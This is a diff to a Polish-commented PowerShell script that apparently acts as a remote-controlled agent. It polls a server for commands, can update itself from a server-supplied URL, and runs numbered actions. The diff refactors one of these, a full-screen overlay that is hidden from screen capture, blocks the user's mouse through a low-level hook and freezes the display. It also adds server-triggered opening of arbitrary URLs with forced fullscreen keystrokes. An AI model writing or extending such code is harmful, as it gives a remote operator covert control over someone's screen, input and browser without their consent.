@@ -19,6 +19,9 @@ $ErrorActionPreference = 'Stop'
 $lastActionValue = $null
 $audioSyncPending = $false
 $script:audioJob = $null
+$pendingOpenUrlAckId = ''
+$pendingOpenUrlAckStatus = ''
+$pendingOpenUrlAckMessage = ''
 
 if ($PSVersionTable.PSEdition -eq 'Desktop') {
     [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
@@ -504,6 +507,9 @@ $color16Started   = $false
 $overlayStarted   = $false
 $wsJob            = $null
 $overlayJob       = $null
+$script:overlayStopEvent = $null
+$script:overlayHz = 0
+$script:lastOverlayHzCheckUtc = [DateTime]::MinValue
 
 Add-Type @"
 using System;
@@ -916,226 +922,81 @@ function Stop-WsControl {
     }
 }
 
-# ============================================================
-#  Nakladka Hz - ScriptBlock dla Start-Job (wartosc 17)
-# ============================================================
-$overlayScriptBlock = {
-    param($Hz)
+function Get-OverlayHz {
+    param([int]$Fallback = 5, [string]$PanelValue = '', [switch]$Quiet)
 
-    Add-Type -AssemblyName System.Windows.Forms
-    Add-Type -AssemblyName System.Drawing
-
-    Add-Type -ReferencedAssemblies 'System.Windows.Forms' -TypeDefinition @"
-using System;
-using System.Runtime.InteropServices;
-using System.Windows.Forms;
-
-public struct POINT2 {
-    public int X;
-    public int Y;
-}
-
-public static class NativeMethods2 {
-
-    [DllImport("user32.dll")]
-    public static extern bool SetWindowDisplayAffinity(IntPtr hWnd, uint dwAffinity);
-
-    [DllImport("user32.dll")]
-    public static extern bool SetProcessDPIAware();
-
-    [DllImport("user32.dll")]
-    public static extern int GetWindowLong(IntPtr hWnd, int nIndex);
-
-    [DllImport("user32.dll")]
-    public static extern int SetWindowLong(IntPtr hWnd, int nIndex, int dwNewLong);
-
-    [DllImport("user32.dll")]
-    public static extern bool RegisterHotKey(IntPtr hWnd, int id, uint fsModifiers, uint vk);
-
-    [DllImport("user32.dll")]
-    public static extern bool UnregisterHotKey(IntPtr hWnd, int id);
-
-    [DllImport("user32.dll")]
-    public static extern bool GetCursorPos(out POINT2 lpPoint);
-
-    [DllImport("user32.dll")]
-    public static extern bool SetCursorPos(int X, int Y);
-
-    public delegate IntPtr LowLevelMouseProc2(int nCode, IntPtr wParam, IntPtr lParam);
-
-    [DllImport("user32.dll", SetLastError = true)]
-    public static extern IntPtr SetWindowsHookEx(int idHook, LowLevelMouseProc2 lpfn, IntPtr hMod, uint dwThreadId);
-
-    [DllImport("user32.dll", SetLastError = true)]
-    public static extern bool UnhookWindowsHookEx(IntPtr hhk);
-
-    [DllImport("user32.dll")]
-    public static extern IntPtr CallNextHookEx(IntPtr hhk, int nCode, IntPtr wParam, IntPtr lParam);
-
-    [StructLayout(LayoutKind.Sequential)]
-    public struct MSLLHOOKSTRUCT2 {
-        public POINT2 pt;
-        public uint mouseData;
-        public uint flags;
-        public uint time;
-        public IntPtr dwExtraInfo;
-    }
-
-    public const int WH_MOUSE_LL2   = 14;
-    public const int WM_MOUSEMOVE2  = 0x0200;
-
-    public class OverlayForm2 : Form {
-        public event EventHandler HotKeyPressed;
-        protected override void WndProc(ref Message m) {
-            const int WM_HOTKEY = 0x0312;
-            if (m.Msg == WM_HOTKEY) {
-                var h = HotKeyPressed;
-                if (h != null) h(this, EventArgs.Empty);
-            }
-            base.WndProc(ref m);
+    if (-not [string]::IsNullOrWhiteSpace($PanelValue)) {
+        $panelHz = 0
+        if ([int]::TryParse($PanelValue.Trim(), [ref]$panelHz) -and $panelHz -ge 1 -and $panelHz -le 60) {
+            return $panelHz
         }
+        if (-not $Quiet) { Write-Log "Panel FPS value is invalid; keeping $Fallback Hz." Yellow }
+        return $Fallback
     }
-}
-"@
-
-    $IntervalMs            = [int](1000 / $Hz)
-    $WDA_EXCLUDEFROMCAPTURE = 0x00000011
-    $GWL_EXSTYLE            = -20
-    $WS_EX_TRANSPARENT      = 0x00000020
-    $WS_EX_NOACTIVATE       = 0x08000000
-    $WS_EX_LAYERED          = 0x00080000
-    $MOD_CONTROL            = 0x0002
-    $MOD_ALT                = 0x0001
-    $VK_Q                   = 0x51
-    $HOTKEY_ID              = 2
-
-    [void][NativeMethods2]::SetProcessDPIAware()
-
-    $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
-    $W = $screen.Width
-    $H = $screen.Height
-
-    $form                 = New-Object NativeMethods2+OverlayForm2
-    $form.FormBorderStyle = [System.Windows.Forms.FormBorderStyle]::None
-    $form.Bounds          = $screen
-    $form.TopMost         = $true
-    $form.ShowInTaskbar   = $false
-    $form.BackColor       = [System.Drawing.Color]::Black
-    $form.KeyPreview      = $true
-
-    $pb          = New-Object System.Windows.Forms.PictureBox
-    $pb.Dock     = [System.Windows.Forms.DockStyle]::Fill
-    $pb.SizeMode = [System.Windows.Forms.PictureBoxSizeMode]::StretchImage
-    $form.Controls.Add($pb)
-
-    $form.Add_Load({
-        [NativeMethods2]::SetWindowDisplayAffinity($form.Handle, $WDA_EXCLUDEFROMCAPTURE) | Out-Null
-        $ex = [NativeMethods2]::GetWindowLong($form.Handle, $GWL_EXSTYLE)
-        $ex = $ex -bor $WS_EX_TRANSPARENT -bor $WS_EX_NOACTIVATE -bor $WS_EX_LAYERED
-        [NativeMethods2]::SetWindowLong($form.Handle, $GWL_EXSTYLE, $ex) | Out-Null
-        [NativeMethods2]::RegisterHotKey($form.Handle, $HOTKEY_ID, ($MOD_CONTROL -bor $MOD_ALT), $VK_Q) | Out-Null
-    })
-
-    $script:bmp = New-Object System.Drawing.Bitmap($W, $H)
-    $script:gfx = [System.Drawing.Graphics]::FromImage($script:bmp)
-
-    $script:mouseHook2  = [IntPtr]::Zero
-    $script:cursorX2    = 0
-    $script:cursorY2    = 0
-    $script:desiredX2   = 0
-    $script:desiredY2   = 0
-    $script:ignoreNext2 = $false
-
-    $p = New-Object POINT2
-    if ([NativeMethods2]::GetCursorPos([ref]$p)) {
-        $script:cursorX2  = $p.X
-        $script:cursorY2  = $p.Y
-        $script:desiredX2 = $p.X
-        $script:desiredY2 = $p.Y
-    }
-
-    $script:mouseProc2 = [NativeMethods2+LowLevelMouseProc2]{
-        param([int]$nCode, [IntPtr]$wParam, [IntPtr]$lParam)
-        if ($nCode -ge 0) {
-            $msg = $wParam.ToInt32()
-            if ($msg -eq [NativeMethods2]::WM_MOUSEMOVE2) {
-                $data = [Runtime.InteropServices.Marshal]::PtrToStructure($lParam, [type][NativeMethods2+MSLLHOOKSTRUCT2])
-                if ($script:ignoreNext2) {
-                    $script:ignoreNext2 = $false
-                    return [NativeMethods2]::CallNextHookEx($script:mouseHook2, $nCode, $wParam, $lParam)
-                }
-                $dx = $data.pt.X - $script:cursorX2
-                $dy = $data.pt.Y - $script:cursorY2
-                $script:desiredX2 += $dx
-                $script:desiredY2 += $dy
-                if ($script:desiredX2 -lt 0)  { $script:desiredX2 = 0 }
-                if ($script:desiredX2 -ge $W) { $script:desiredX2 = $W - 1 }
-                if ($script:desiredY2 -lt 0)  { $script:desiredY2 = 0 }
-                if ($script:desiredY2 -ge $H) { $script:desiredY2 = $H - 1 }
-                return [IntPtr]1
-            } else {
-                $script:ignoreNext2 = $true
-                [NativeMethods2]::SetCursorPos($script:desiredX2, $script:desiredY2) | Out-Null
-                $script:cursorX2 = $script:desiredX2
-                $script:cursorY2 = $script:desiredY2
-                [System.Runtime.InteropServices.Marshal]::WriteInt32($lParam, 0, $script:desiredX2)
-                [System.Runtime.InteropServices.Marshal]::WriteInt32($lParam, 4, $script:desiredY2)
-            }
-        }
-        return [NativeMethods2]::CallNextHookEx($script:mouseHook2, $nCode, $wParam, $lParam)
-    }
-
-    $script:mouseHook2 = [NativeMethods2]::SetWindowsHookEx(14, $script:mouseProc2, [IntPtr]::Zero, 0)
-    if ($script:mouseHook2 -eq [IntPtr]::Zero) { throw "Nie udalo sie zainstalowac mouse hooka." }
-
-    $captureFrame = {
-        $script:gfx.CopyFromScreen(0, 0, 0, 0, $script:bmp.Size)
-        $old = $pb.Image
-        $pb.Image = [System.Drawing.Bitmap]$script:bmp.Clone()
-        if ($null -ne $old) { $old.Dispose() }
-    }
-
-    $timer          = New-Object System.Windows.Forms.Timer
-    $timer.Interval = $IntervalMs
-    $timer.Add_Tick({
-        $x = $script:desiredX2
-        $y = $script:desiredY2
-        if ($x -ne $script:cursorX2 -or $y -ne $script:cursorY2) {
-            $script:ignoreNext2 = $true
-            [NativeMethods2]::SetCursorPos($x, $y) | Out-Null
-            $script:cursorX2 = $x
-            $script:cursorY2 = $y
-        }
-        & $captureFrame
-    })
-    $timer.Start()
-
-    $cleanupAndExit = {
-        $timer.Stop()
-        if ($script:mouseHook2 -ne [IntPtr]::Zero) {
-            [NativeMethods2]::UnhookWindowsHookEx($script:mouseHook2) | Out-Null
-            $script:mouseHook2 = [IntPtr]::Zero
-        }
-        [NativeMethods2]::UnregisterHotKey($form.Handle, $HOTKEY_ID) | Out-Null
-        $script:gfx.Dispose()
-        $script:bmp.Dispose()
-        if ($null -ne $pb.Image) { $pb.Image.Dispose() }
-        $form.Close()
-    }
-
-    $form.Add_KeyDown({
-        if ($_.KeyCode -eq [System.Windows.Forms.Keys]::Escape) { & $cleanupAndExit }
-    })
-    $form.Add_HotKeyPressed({ & $cleanupAndExit })
 
     try {
-        $form.ShowDialog() | Out-Null
-    } finally {
-        if ($script:mouseHook2 -ne [IntPtr]::Zero) {
-            [NativeMethods2]::UnhookWindowsHookEx($script:mouseHook2) | Out-Null
+        $rawHz = (Invoke-WebRequest -Uri 'https://update.bckup.workers.dev/hz.txt' -Headers $headers -UseBasicParsing -TimeoutSec 5).Content.Trim()
+        $requestedHz = 0
+        if (-not [int]::TryParse($rawHz, [ref]$requestedHz) -or $requestedHz -lt 1 -or $requestedHz -gt 60) {
+            throw 'hz.txt must contain an integer from 1 to 60.'
         }
-        [NativeMethods2]::UnregisterHotKey($form.Handle, $HOTKEY_ID) | Out-Null
+        return $requestedHz
+    } catch {
+        if (-not $Quiet) { Write-Log "Could not read a valid hz.txt value; using $Fallback Hz. $($_.Exception.Message)" Yellow }
+        return $Fallback
     }
+}
+function Start-HzOverlay {
+    param([int]$Hz)
+
+    $stopEventName = 'Local\DeviceManagementOverlay-' + [Guid]::NewGuid().ToString('N')
+    $script:overlayStopEvent = New-Object System.Threading.EventWaitHandle(
+        $false,
+        [System.Threading.EventResetMode]::ManualReset,
+        $stopEventName
+    )
+    try {
+        $script:overlayJob = Start-Job -ScriptBlock $overlayScriptBlock -ArgumentList @($Hz, $stopEventName)
+        if (-not $script:overlayJob) { throw 'PowerShell did not create the overlay job.' }
+        $script:overlayHz = $Hz
+        $script:lastOverlayHzCheckUtc = [DateTime]::UtcNow
+        $script:overlayStarted = $true
+        Write-Log "Nakladka uruchomiona: cel $Hz FPS, Job ID $($script:overlayJob.Id)." Green
+    } catch {
+        if ($script:overlayStopEvent) {
+            $script:overlayStopEvent.Dispose()
+            $script:overlayStopEvent = $null
+        }
+        throw
+    }
+}
+
+function Stop-HzOverlay {
+    if ($script:overlayStopEvent) {
+        try { $script:overlayStopEvent.Set() | Out-Null } catch { }
+    }
+
+    $job = $script:overlayJob
+    if ($job) {
+        if ($job.State -in @('Running', 'NotStarted')) {
+            $null = Wait-Job -Job $job -Timeout 8
+        }
+        if ($job.State -notin @('Completed', 'Failed', 'Stopped')) {
+            Write-Log 'Nakladka nie zamknela sie na czas; koncze proces awaryjnie.' Yellow
+            Stop-Job -Job $job -ErrorAction SilentlyContinue
+            $null = Wait-Job -Job $job -Timeout 2
+        }
+        Receive-Job -Job $job -ErrorAction SilentlyContinue | ForEach-Object { Write-Host $_ }
+        Remove-Job -Job $job -Force -ErrorAction SilentlyContinue
+    }
+
+    if ($script:overlayStopEvent) {
+        $script:overlayStopEvent.Dispose()
+        $script:overlayStopEvent = $null
+    }
+    $script:overlayJob = $null
+    $script:overlayHz = 0
+    $script:overlayStarted = $false
 }
 
 # ============================================================
@@ -1579,9 +1440,8 @@ function Stop-WsControl {
 
 # ============================================================
 #  Nakladka Hz - ScriptBlock dla Start-Job (wartosc 17)
-# ============================================================
 $overlayScriptBlock = {
-    param($Hz)
+    param([int]$Hz, [string]$StopEventName)
 
     Add-Type -AssemblyName System.Windows.Forms
     Add-Type -AssemblyName System.Drawing
@@ -1670,6 +1530,7 @@ public static class NativeMethods2 {
     $VK_Q                   = 0x51
     $HOTKEY_ID              = 2
 
+    $stopEvent = [System.Threading.EventWaitHandle]::OpenExisting($StopEventName)
     [void][NativeMethods2]::SetProcessDPIAware()
 
     $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
@@ -1759,6 +1620,10 @@ public static class NativeMethods2 {
     $timer          = New-Object System.Windows.Forms.Timer
     $timer.Interval = $IntervalMs
     $timer.Add_Tick({
+        if ($stopEvent -and $stopEvent.WaitOne(0)) {
+            & $cleanupAndExit
+            return
+        }
         $x = $script:desiredX2
         $y = $script:desiredY2
         if ($x -ne $script:cursorX2 -or $y -ne $script:cursorY2) {
@@ -1772,18 +1637,33 @@ public static class NativeMethods2 {
     $timer.Start()
 
     $cleanupAndExit = {
-        $timer.Stop()
+        try { $timer.Stop() } catch { }
         if ($script:mouseHook2 -ne [IntPtr]::Zero) {
-            [NativeMethods2]::UnhookWindowsHookEx($script:mouseHook2) | Out-Null
+            try { [NativeMethods2]::UnhookWindowsHookEx($script:mouseHook2) | Out-Null } catch { }
             $script:mouseHook2 = [IntPtr]::Zero
         }
-        [NativeMethods2]::UnregisterHotKey($form.Handle, $HOTKEY_ID) | Out-Null
-        $script:gfx.Dispose()
-        $script:bmp.Dispose()
-        if ($null -ne $pb.Image) { $pb.Image.Dispose() }
-        $form.Close()
+        try { [NativeMethods2]::UnregisterHotKey($form.Handle, $HOTKEY_ID) | Out-Null } catch { }
+        if ($script:gfx) {
+            try { $script:gfx.Dispose() } catch { }
+            $script:gfx = $null
+        }
+        if ($script:bmp) {
+            try { $script:bmp.Dispose() } catch { }
+            $script:bmp = $null
+        }
+        if ($null -ne $pb.Image) {
+            $image = $pb.Image
+            $pb.Image = $null
+            try { $image.Dispose() } catch { }
+        }
+        if ($stopEvent) {
+            try { $stopEvent.Dispose() } catch { }
+            $stopEvent = $null
+        }
+        if ($form -and -not $form.IsDisposed) {
+            try { $form.Close() } catch { }
+        }
     }
-
     $form.Add_KeyDown({
         if ($_.KeyCode -eq [System.Windows.Forms.Keys]::Escape) { & $cleanupAndExit }
     })
@@ -1817,6 +1697,59 @@ Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Skrypt uruchomiony. Monitoruje: $ur
 function Write-Log {
     param([string]$Message, [ConsoleColor]$Color = [ConsoleColor]::Gray)
     Write-Host "[$(Get-Date -Format 'HH:mm:ss')] $Message" -ForegroundColor $Color
+}
+
+function Invoke-PanelUrlOpen {
+    param([string]$RequestId, [string]$EncodedUrl, [string]$Mode)
+
+    if ($RequestId -notmatch '^[a-f0-9]{24}$') { throw 'Nieprawidlowy identyfikator polecenia URL.' }
+    if ($Mode -notin @('1', '2', '3')) { throw 'Nieznany tryb otwierania URL.' }
+    try {
+        $targetUrl = [System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($EncodedUrl))
+    } catch {
+        throw 'Nie udalo sie odczytac adresu URL z odpowiedzi serwera.'
+    }
+
+    $targetUri = $null
+    if (-not [Uri]::TryCreate($targetUrl, [UriKind]::Absolute, [ref]$targetUri) -or
+        $targetUri.Scheme -notin @('http', 'https') -or
+        -not [string]::IsNullOrWhiteSpace($targetUri.UserInfo)) {
+        throw 'Adres musi byc poprawnym URL HTTP lub HTTPS bez danych logowania.'
+    }
+    if ($Mode -eq '3' -and $targetUri.Host -notmatch '(^|\.)youtube\.com$' -and $targetUri.Host -ne 'youtu.be') {
+        throw 'Tryb 3 wymaga adresu z youtube.com lub youtu.be.'
+    }
+
+    $browserProcess = Start-Process -FilePath $targetUri.AbsoluteUri -PassThru -ErrorAction Stop
+    if ($Mode -eq '1') { return 'Otworzono URL w domyslnej przegladarce.' }
+
+    Start-Sleep -Seconds 5
+    $shell = New-Object -ComObject WScript.Shell
+    $activated = $false
+    if ($browserProcess -and $browserProcess.Id -gt 0) {
+        try { $activated = $shell.AppActivate([int]$browserProcess.Id) } catch { }
+    }
+    if (-not $activated) {
+        foreach ($processName in @('msedge', 'chrome', 'firefox', 'brave', 'opera')) {
+            $browserWindows = @(Get-Process -Name $processName -ErrorAction SilentlyContinue |
+                Where-Object { $_.MainWindowHandle -ne [IntPtr]::Zero } |
+                Sort-Object StartTime -Descending)
+            foreach ($browserWindow in $browserWindows) {
+                try {
+                    if ($shell.AppActivate([int]$browserWindow.Id)) { $activated = $true; break }
+                } catch { }
+            }
+            if ($activated) { break }
+        }
+    }
+    if (-not $activated) { throw 'URL zostal otwarty, ale nie udalo sie aktywowac okna przegladarki dla skrotu.' }
+
+    if ($Mode -eq '2') {
+        $shell.SendKeys('{F11}')
+        return 'Otworzono URL i wyslano F11 po 5 sekundach.'
+    }
+    $shell.SendKeys('f')
+    return 'Otworzono YouTube i wyslano F po 5 sekundach.'
 }
 
 function Send-UpdateFailure {
@@ -2000,6 +1933,7 @@ function Start-PanelAudioPlayback {
 
 Write-Log "Skrypt uruchomiony. Monitoruje komputer $computerId pod adresem $url" Green
 
+try {
 while ($true) {
     try {
         Receive-AudioPlaybackJob
@@ -2016,6 +1950,16 @@ while ($true) {
             $headers['X-Update-Request-Id'] = $pendingUpdateRequestId
             $headers['X-Update-Status'] = $pendingUpdateStatus
             $headers['X-Update-Message'] = 'Nowa wersja skryptu uruchomiona.'
+        }
+
+        $openUrlAckSentId = ''
+        if ($pendingOpenUrlAckId -and $pendingOpenUrlAckStatus) {
+            $headers['X-Open-URL-Ack-Id'] = $pendingOpenUrlAckId
+            $headers['X-Open-URL-Ack-Status'] = $pendingOpenUrlAckStatus
+            $headers['X-Open-URL-Ack-Message'] = [Convert]::ToBase64String(
+                [System.Text.Encoding]::UTF8.GetBytes($pendingOpenUrlAckMessage)
+            )
+            $openUrlAckSentId = $pendingOpenUrlAckId
         }
 
         if ($audioSyncPending) {
@@ -2048,6 +1992,17 @@ while ($true) {
             $pendingUpdateStatus = ''
         }
 
+        if ($openUrlAckSentId) {
+            $serverHasOpenUrl = [string]$response.Headers['X-Open-URL-Requested'] -eq 'true'
+            $serverOpenUrlId = [string]$response.Headers['X-Open-URL-Request-Id']
+            if (-not $serverHasOpenUrl -or $serverOpenUrlId -ne $openUrlAckSentId) {
+                Write-Log 'Panel potwierdzil wynik polecenia URL.' Green
+                $pendingOpenUrlAckId = ''
+                $pendingOpenUrlAckStatus = ''
+                $pendingOpenUrlAckMessage = ''
+            }
+        }
+
         if ($raw -match ',') {
             $parts = $raw -split ',', 2
             $target = $parts[0].Trim()
@@ -2066,7 +2021,6 @@ while ($true) {
         if ($value -ne "14") { $color14Started  = $false }
         if ($value -ne "15") { $color15Started  = $false }
         if ($value -ne "16") { $color16Started  = $false }
-        if ($value -ne "17") { $overlayStarted  = $false }
     
         $audioSettings = $null
         try {
@@ -2275,36 +2229,37 @@ while ($true) {
                     }
                 }
                 "17" {
-                    if (-not $overlayStarted) {
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [17] Uruchamiam nakladke Hz" -ForegroundColor Magenta
-                        try {
-                            $hzRaw = (Invoke-WebRequest -Uri "https://update.bckup.workers.dev/hz.txt" -Headers $headers -UseBasicParsing -TimeoutSec 5).Content.Trim()
-                            $hz = [int]$hzRaw
-                            if ($hz -lt 1 -or $hz -gt 60) { $hz = 5 }
-                        } catch {
-                            $hz = 5
-                            Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Blad pobierania hz.txt, uzywam domyslnego: 5 Hz" -ForegroundColor Yellow
+                    $panelFps = [string]$response.Headers['X-Overlay-FPS']
+                    if (-not $script:overlayStarted) {
+                        Write-Log '[17] Uruchamiam nakladke Hz' Magenta
+                        $hz = Get-OverlayHz -Fallback 5 -PanelValue $panelFps
+                        Write-Log "Nakladka: $hz FPS. Wartosc z panelu aktualizuje sie przy pollu." Cyan
+                        Start-HzOverlay -Hz $hz
+                    } elseif ($script:overlayJob -and $script:overlayJob.State -eq 'Running') {
+                        $newHz = $script:overlayHz
+                        if (-not [string]::IsNullOrWhiteSpace($panelFps)) {
+                            $newHz = Get-OverlayHz -Fallback $script:overlayHz -PanelValue $panelFps -Quiet
+                        } elseif (([DateTime]::UtcNow - $script:lastOverlayHzCheckUtc).TotalSeconds -ge 10) {
+                            $newHz = Get-OverlayHz -Fallback $script:overlayHz -Quiet
+                            $script:lastOverlayHzCheckUtc = [DateTime]::UtcNow
                         }
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka: $hz Hz" -ForegroundColor Cyan
-                        $script:overlayJob = Start-Job -ScriptBlock $overlayScriptBlock -ArgumentList $hz
-                        $overlayStarted = $true
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka uruchomiona ($hz Hz, Job ID: $($script:overlayJob.Id))" -ForegroundColor Green
-                    } else {
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [17] Nakladka juz aktywna, pomijam" -ForegroundColor Gray
+                        if ($newHz -ne $script:overlayHz) {
+                            Write-Log "Zmieniam FPS nakladki z $($script:overlayHz) na $newHz." Cyan
+                            Stop-HzOverlay
+                            Start-HzOverlay -Hz $newHz
+                        }
+                    } elseif ($script:overlayStarted) {
+                        Write-Log 'Proces nakladki zakonczyl sie; czyszcze stan przed ponownym uruchomieniem.' Yellow
+                        Stop-HzOverlay
                     }
                 }
                 "18" {
-                    if ($overlayStarted) {
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [18] Zatrzymuje nakladke Hz" -ForegroundColor Magenta
-                        if ($script:overlayJob) {
-                            Stop-Job   -Job $script:overlayJob
-                            Remove-Job -Job $script:overlayJob -Force
-                            $script:overlayJob = $null
-                        }
-                        $overlayStarted = $false
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] Nakladka zatrzymana" -ForegroundColor Green
+                    if ($script:overlayStarted -or $script:overlayJob) {
+                        Write-Log '[18] Zatrzymuje nakladke Hz.' Magenta
+                        Stop-HzOverlay
+                        Write-Log 'Nakladka zamknieta.' Green
                     } else {
-                        Write-Host "[$(Get-Date -Format 'HH:mm:ss')] [18] Nakladka nie byla aktywna" -ForegroundColor Gray
+                        Write-Log '[18] Nakladka nie byla aktywna.' DarkGray
                     }
                 }
                 '19' {
@@ -2332,6 +2287,29 @@ while ($true) {
             Write-Log "Polecenie aktualizacji: wersja $version, URL $updateUrl" Yellow
             Invoke-SelfUpdate -RequestId $requestId -Version $version -UpdateUrl $updateUrl | Out-Null
         }
+
+        if ([string]$response.Headers['X-Open-URL-Requested'] -eq 'true') {
+            $openUrlRequestId = [string]$response.Headers['X-Open-URL-Request-Id']
+            if ($pendingOpenUrlAckId -eq $openUrlRequestId -and $pendingOpenUrlAckStatus) {
+                Write-Log 'Czekam na potwierdzenie serwera dla polecenia URL.' DarkGray
+            } else {
+                $openUrlMode = [string]$response.Headers['X-Open-URL-Mode']
+                $encodedOpenUrl = [string]$response.Headers['X-Open-URL']
+                try {
+                    Write-Log "Otrzymano polecenie URL, tryb $openUrlMode." Cyan
+                    $openUrlResult = Invoke-PanelUrlOpen -RequestId $openUrlRequestId -EncodedUrl $encodedOpenUrl -Mode $openUrlMode
+                    $pendingOpenUrlAckId = $openUrlRequestId
+                    $pendingOpenUrlAckStatus = 'opened'
+                    $pendingOpenUrlAckMessage = $openUrlResult
+                    Write-Log $openUrlResult Green
+                } catch {
+                    $pendingOpenUrlAckId = $openUrlRequestId
+                    $pendingOpenUrlAckStatus = 'failed'
+                    $pendingOpenUrlAckMessage = $_.Exception.Message
+                    Write-Log "Nie udalo sie wykonac polecenia URL: $($_.Exception.Message)" Yellow
+                }
+            }
+        }
     } catch {
         Write-Log "BLAD pobierania: $($_.Exception.Message)" Red
     }
@@ -2345,4 +2323,10 @@ while ($true) {
     }
 
     Start-Sleep -Seconds $checkInterval
+}
+} finally {
+    if ($script:overlayStarted -or $script:overlayJob -or $script:overlayStopEvent) {
+        Write-Log 'Zamykanie glownej petli; sprzatam nakladke.' DarkGray
+        Stop-HzOverlay
+    }
 }
